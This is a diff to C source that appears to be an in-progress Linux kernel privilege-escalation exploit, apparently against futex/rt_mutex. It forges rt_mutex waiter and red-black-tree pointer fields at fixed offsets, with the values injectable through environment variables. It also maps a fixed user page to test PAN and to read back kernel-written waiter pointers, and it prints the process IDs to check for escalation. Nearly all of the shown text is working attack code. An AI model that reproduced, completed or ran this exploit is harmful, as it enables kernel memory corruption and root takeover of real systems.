@@ -1562,7 +1562,8 @@ static void stamp_waiter(void)
                 *(uint32_t *)(fs + 0x48) = 110;
                 *(uint64_t *)(fs + 0x50) = 0;
                 *(uint64_t *)(fs + 0x58) = 0;             /* rt_mutex.wait_lock */
-                *(uint64_t *)(fs + 0x60) = waiter;         /* waiters.rb_node */
+                *(uint64_t *)(fs + 0x60) = getenv("G12_W_ROOT")
+                    ? (uint64_t)strtoull(getenv("G12_W_ROOT"), NULL, 0) : waiter; /* waiters.rb_node(=root->rb_node 写点) */
                 *(uint64_t *)(fs + 0x68) = getenv("G12_W_LEFTMOST")
                     ? (uint64_t)strtoull(getenv("G12_W_LEFTMOST"), NULL, 0) : waiter; /* rb_leftmost â top waiter */
                 *(uint64_t *)(fs + 0x70) = getenv("G12_W_OWNER")
@@ -2380,8 +2381,38 @@ static void show_ids(const char *tag)
            (int)getuid(), (int)geteuid(), (int)getgid(), (int)getegid());
 }
 
+
+/* ★ A156: 固定用户页 —— 用于验证内核对用户页的可访问性（PAN）并读回 [7] 写入的 waiter 指针 */
+#define GL_FAKE_ADDR 0x2000000000UL
+static unsigned long *g_fake;
+static void *fake_watch(void *a){
+    (void)a; int printed=0; unsigned long last=0;
+    for(;;){
+        if(g_fake){
+            unsigned long v0=g_fake[0], v1=g_fake[1], v4=g_fake[4];
+            if((v0|v1|v4) && (!printed || v1!=last)){
+                char b[160]; int n=snprintf(b,sizeof b,"[fake] w0=%#lx w1=%#lx w4=%#lx\n",v0,v1,v4);
+                int fd=open("/dev/console",O_WRONLY); if(fd>=0){ write(fd,b,n); close(fd);} 
+                fwrite(b,1,n,stderr);
+                printed=1; last=v1;
+            }
+        }
+        usleep(300000);
+    }
+    return 0;
+}
 int main(int argc, char **argv)
 {
+    if (getenv("G12_FAKE_PAGE")) {
+        g_fake = mmap((void*)GL_FAKE_ADDR, 4096, PROT_READ|PROT_WRITE,
+                      MAP_PRIVATE|MAP_ANONYMOUS|MAP_FIXED, -1, 0);
+        if (g_fake != MAP_FAILED) {
+            memset(g_fake, 0, 4096);
+            printf("[fake] page mapped at %p\n", (void*)g_fake);
+            pthread_t ft; pthread_create(&ft, NULL, fake_watch, NULL);
+        } else { printf("[fake] mmap FIXED failed errno=%d\n", errno); g_fake=NULL; }
+    }
+
     install_segv();
     setvbuf(stdout, NULL, _IONBF, 0);   /* 2129: 无缓冲，设备重启也能保住日志 */
     pthread_t thH, thT1, thT2, thW, thHB;
